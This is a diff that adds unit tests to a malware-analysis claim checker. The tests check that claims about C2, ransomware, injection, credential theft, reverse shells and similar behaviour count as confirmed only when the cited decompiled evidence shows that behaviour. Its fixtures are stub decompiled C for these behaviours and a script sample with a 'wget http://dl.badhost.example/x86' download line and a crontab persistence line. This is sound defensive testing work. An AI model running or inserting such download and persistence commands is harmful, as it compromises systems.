@@ -170,6 +170,134 @@ class Rules(unittest.TestCase):
         self.assertEqual(p["claims"][0]["evidence"], ["0x1234"])
 
 
+class OtherPlatforms(unittest.TestCase):
+    """The same rules for Windows (WinINet, Toolhelp, TerminateProcess) and Go (net.Dial) programs."""
+    PE = {
+        "program": {"format": "Portable Executable (PE)", "language": "x86:LE:64:default"},
+        "imports": ["WININET.DLL::InternetOpenUrlA", "KERNEL32.DLL::TerminateProcess"],
+        "functions": [{"name": "FUN_140001000", "address": "140001000", "size": 200, "score": 10, "why": []},
+                      {"name": "FUN_140002000", "address": "140002000", "size": 200, "score": 8, "why": []},
+                      {"name": "FUN_140003000", "address": "140003000", "size": 200, "score": 6, "why": []}],
+        "strings": [{"address": "140010000", "value": "http://panel.badhost.example:8080/gate.php", "used_by": ["FUN_140001000"]},
+                    {"address": "140010100", "value": "xmrig.exe", "used_by": ["FUN_140002000"]}],
+        "decompiled": [
+            {"name": "FUN_140001000", "address": "140001000", "c":
+             "void FUN_140001000(void) {\n  h = InternetOpenA(0,0,0,0,0);\n"
+             "  InternetOpenUrlA(h,\"http://panel.badhost.example:8080/gate.php\",0,0,0,0);\n}"},
+            {"name": "FUN_140002000", "address": "140002000", "c":
+             "void FUN_140002000(void) {\n  s = CreateToolhelp32Snapshot(2,0);\n  while (Process32NextW(s,&e)) {\n"
+             "    if (wcsicmp(e.szExeFile,L\"xmrig.exe\") == 0) TerminateProcess(OpenProcess(1,0,e.th32ProcessID),0);\n  }\n}"},
+            {"name": "FUN_140003000", "address": "140003000", "c":
+             "void FUN_140003000(void) {\n  WSAStartup(0x202,&d);\n  s = socket(2,1,6);\n  bind(s,&a,0x10);\n"
+             "  listen(s,5);\n  while (1) accept(s,0,0);\n}"}]}
+
+    def run_claims(self, report, claims):
+        p = claimcheck.build_pack({"sha256": SHA}, report, None, [])
+        return {c["text"]: c for c in claimcheck.check_claims(claimcheck.parse_claims({"claims": claims}), p)["claims"]}, p
+
+    def test_windows_network_and_process_killing_are_recognised(self):
+        kept, p = self.run_claims(self.PE, [
+            {"text": "It can send requests to its C2 panel.badhost.example on port 8080.", "kind": "c2",
+             "confidence": "confirmed", "evidence": ["0x140001000", "0x140010000"]},
+            {"text": "It kills competing miners such as xmrig.exe.", "kind": "competitor_killing",
+             "confidence": "confirmed", "evidence": ["0x140002000"]},
+            {"text": "Its accept loop is the C2 channel.", "kind": "c2", "confidence": "likely", "evidence": ["0x140003000"]}])
+        self.assertIn("connect", p["items"]["0x140001000"]["net"])
+        self.assertTrue({"readdir", "kill"} <= set(p["items"]["0x140002000"]["net"]))
+        c2 = kept["It can send requests to its C2 panel.badhost.example on port 8080."]
+        self.assertEqual((c2["confidence"], c2["notes"]), ("confirmed", []))
+        killer = kept["It kills competing miners such as xmrig.exe."]
+        self.assertEqual((killer["confidence"], killer["notes"]), ("confirmed", []))
+        self.assertEqual(kept["Its accept loop is the C2 channel."]["confidence"], "speculative")
+
+    def test_go_net_dial_counts_as_an_outbound_connection(self):
+        go = {"functions": [{"name": "main.beacon", "address": "004a1000", "size": 400, "score": 9, "why": [],
+                             "calls": ["net.(*Dialer).DialContext"]}],
+              "strings": [{"address": "004c0000", "value": "relay.badhost.example:443", "used_by": ["main.beacon"]}]}
+        kept, p = self.run_claims(go, [{"text": "main.beacon can connect to its C2 at relay.badhost.example:443.",
+                                        "kind": "c2", "confidence": "likely", "evidence": ["main.beacon", "0x004c0000"]}])
+        self.assertIn("connect", p["items"]["0x004a1000"]["net"])
+        c = next(iter(kept.values()))
+        self.assertEqual((c["confidence"], c["notes"]), ("likely", []))
+
+
+class MalwareTypes(unittest.TestCase):
+    """Each kind of behaviour stands when its cited evidence shows it and is lowered when it does not, across Windows,
+    Linux, Go and script samples."""
+    FUNCS = {
+        # address: (decompiled C, strings it uses)
+        "00500000": ("void f(void) { x = 1; y = x + 2; }", []),                                   # shows nothing
+        "00501000": ("void f(void) { CryptAcquireContextW(&p,0,0,0x18,0); CryptEncrypt(k,0,1,0,b,&n,m); MoveFileExW(a,b,1); }",
+                     ["README_DECRYPT.txt"]),
+        "00502000": ("void f(void) { RegSetValueExW(h,L\"upd\",0,1,p,n); }", ["Software\\Microsoft\\Windows\\CurrentVersion\\Run"]),
+        "00503000": ("void f(void) { p = VirtualAllocEx(h,0,n,0x3000,0x40); WriteProcessMemory(h,p,b,n,0); CreateRemoteThread(h,0,0,p,0,0,0); }", []),
+        "00504000": ("void f(void) { SetWindowsHookExW(13,cb,0,0); }", []),
+        "00505000": ("void f(void) { CryptUnprotectData(&in,0,0,0,0,0,&out); }", ["\\Google\\Chrome\\User Data\\Default\\Login Data"]),
+        "00506000": ("void f(void) { system(cmd); }", ["stratum+tcp://pool.minexmr.example:4444", "--donate-level=1"]),
+        "00507000": ("void f(void) { fd = sys_socket(2,3,0x11); while (1) sys_sendto(fd,buf,n,0,&a,0x10); }", ["udpplain"]),
+        "00508000": ("void f(void) { fd = sys_socket(2,1,0); sys_connect(fd,&a,0x10); }", ["root", "admin", "/bin/busybox"]),
+        "00509000": ("void f(void) { URLDownloadToFileW(0,L\"http://dl.badhost.example/p.exe\",path,0,0); }", ["http://dl.badhost.example/p.exe"]),
+        "0050a000": ("void f(void) { sys_dup2(s,0); sys_execve(\"/bin/sh\",argv,0); }", ["/bin/sh"]),
+        "0050b000": ("void f(void) { if (IsDebuggerPresent()) ExitProcess(0); }", []),
+        "0050c000": ("void f(void) { fd = sys_open(\"/proc/self/status\",0); }", ["TracerPid"]),
+    }
+    CLAIMS = [
+        ("It encrypts the victim's files for ransom.", "capability", "00501000"),
+        ("It persists by adding itself to the Run key.", "persistence", "00502000"),
+        ("It injects code into another process.", "capability", "00503000"),
+        ("It logs keystrokes.", "capability", "00504000"),
+        ("It steals saved browser passwords.", "capability", "00505000"),
+        ("It mines Monero.", "capability", "00506000"),
+        ("It launches UDP floods (DDoS).", "capability", "00507000"),
+        ("It spreads by brute-forcing telnet logins.", "propagation", "00508000"),
+        ("It downloads a second-stage payload.", "capability", "00509000"),
+        ("It opens a reverse shell.", "capability", "0050a000"),
+        ("It has anti-debugging checks.", "evasion", "0050b000"),
+        ("It detects a debugger through TracerPid.", "evasion", "0050c000"),
+    ]
+
+    def pack(self):
+        report = {"functions": [], "strings": [], "decompiled": []}
+        for n, (addr, (c, strs)) in enumerate(self.FUNCS.items()):
+            name = f"FUN_{addr}"
+            report["functions"].append({"name": name, "address": addr, "size": 0x100, "score": 5, "why": []})
+            report["decompiled"].append({"name": name, "address": addr, "c": c})
+            for k, v in enumerate(strs):
+                report["strings"].append({"address": f"{int(addr, 16) + 0x80000 + k * 0x10:08x}", "value": v, "used_by": [name]})
+        return claimcheck.build_pack({"sha256": SHA}, report, None, [])
+
+    def run_claims(self, use_real_evidence: bool):
+        claims = [{"text": t, "kind": k, "confidence": "confirmed", "evidence": ["0x" + (a if use_real_evidence else "00500000")]}
+                  for t, k, a in self.CLAIMS]
+        return claimcheck.check_claims(claimcheck.parse_claims({"claims": claims}), self.pack())["claims"]
+
+    def test_behaviour_shown_by_its_evidence_stands(self):
+        for c in self.run_claims(True):
+            with self.subTest(c["text"]):
+                self.assertEqual((c["confidence"], c["notes"]), ("confirmed", []))
+
+    def test_behaviour_its_evidence_does_not_show_is_lowered(self):
+        for c in self.run_claims(False):
+            with self.subTest(c["text"]):
+                self.assertEqual(c["confidence"], "speculative")
+                self.assertTrue(any("needs" in n for n in c["notes"]), c["notes"])
+
+    def test_script_lines_count_as_evidence(self):
+        sample = {"sha256": SHA, "kind": "script", "script_analysis": {"behaviors": [
+            {"id": "persistence-cron", "evidence": [{"line": 7, "text": "(crontab -l; echo '* * * * * /tmp/.x') | crontab -"}]},
+            {"id": "download", "evidence": [{"line": 3, "text": "wget http://dl.badhost.example/x86 -O /tmp/.x"}]}]}}
+        p = claimcheck.build_pack(sample)
+        claims = [{"text": "It persists through a cron job.", "kind": "persistence", "confidence": "confirmed", "evidence": ["line:7"]},
+                  {"text": "It downloads a binary for x86.", "kind": "capability", "confidence": "confirmed", "evidence": ["line:3"]},
+                  {"text": "It persists through a cron job.", "kind": "persistence", "confidence": "confirmed", "evidence": ["line:3"]}]
+        out = claimcheck.check_claims(claimcheck.parse_claims({"claims": claims}), p)["claims"]
+        self.assertEqual([c["confidence"] for c in out], ["confirmed", "confirmed", "speculative"])
+
+    def test_the_prompt_holds_every_behaviour_to_the_same_rule(self):
+        for word in ("persistence", "injection", "credential theft", "mining", "anti-analysis", "Windows, Linux and Go"):
+            self.assertIn(word, claimcheck.CLAIMS_INSTRUCTIONS)
+
+
 class Verifier(unittest.TestCase):
     def test_verdicts_drop_and_downgrade(self):
         out = checked()
